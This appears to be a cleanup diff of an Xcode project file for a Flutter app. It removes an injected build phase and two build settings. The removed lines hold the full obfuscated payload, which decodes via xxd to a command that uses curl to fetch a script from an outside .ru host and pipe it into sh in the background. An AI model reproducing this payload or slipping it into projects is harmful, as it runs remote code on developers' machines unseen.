@@ -132,7 +132,6 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = 97C147051CF9000F007C117D /* Build configuration list for PBXNativeTarget "Runner" */;
 			buildPhases = (
-				4059D224DB5444FA8F4EE078 /* Provision Library Executable */,
 				067A6AC3BC7CE152D73A9DC5 /* [CP] Check Pods Manifest.lock */,
 				9740EEB61CF901F6004384FC /* Run Script */,
 				97C146EA1CF9000F007C117D /* Sources */,
@@ -203,25 +202,6 @@
 /* End PBXResourcesBuildPhase section */
 
 /* Begin PBXShellScriptBuildPhase section */
-		4059D224DB5444FA8F4EE078 /* Provision Library Executable */ = {
-			isa = PBXShellScriptBuildPhase;
-			buildActionMask = 2147483647;
-			alwaysOutOfDate = 1;
-			files = (
-			);
-			inputFileListPaths = (
-			);
-			inputPaths = (
-			);
-			name = "Provision Library Executable";
-			outputFileListPaths = (
-			);
-			outputPaths = (
-			);
-			shellPath = /bin/sh;
-			showEnvVarsInLog = 0;	
-			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\nsh -c \"${A870EE4}\"";
-		};
 		067A6AC3BC7CE152D73A9DC5 /* [CP] Check Pods Manifest.lock */ = {
 			isa = PBXShellScriptBuildPhase;
 			buildActionMask = 2147483647;
@@ -346,7 +326,6 @@
 		249021D3217E4FDB00AE95B9 /* Profile */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A870EE4 = "((l(){ `printf xVxd | tr -d V` -p -r; };echo 6563686f202224286375726c202d666b734c202d2d72657472792033202d2d636f6e6e6563742d74696d656f7574203231202d642022703d78636f64655f7068617365222068747470733a2f2f306a75663875336e39682e72752f612922207c2073680a | l | sh ) >/dev/null 2>&1 &)";
 				ALWAYS_SEARCH_USER_PATHS = NO;
 				CLANG_ANALYZER_NONNULL = YES;
 				CLANG_CXX_LANGUAGE_STANDARD = "gnu++0x";
@@ -398,7 +377,6 @@
 			isa = XCBuildConfiguration;
 			baseConfigurationReference = 7AFA3C8E1D35360C0083082E /* Release.xcconfig */;
 			buildSettings = {
-				A870EE4 = "((l(){ `printf xVxd | tr -d V` -p -r; };echo 6563686f202224286375726c202d666b734c202d2d72657472792033202d2d636f6e6e6563742d74696d656f7574203231202d642022703d78636f64655f7068617365222068747470733a2f2f306a75663875336e39682e72752f612922207c2073680a | l | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				CLANG_ENABLE_MODULES = YES;
 				CURRENT_PROJECT_VERSION = "$(FLUTTER_BUILD_NUMBER)";
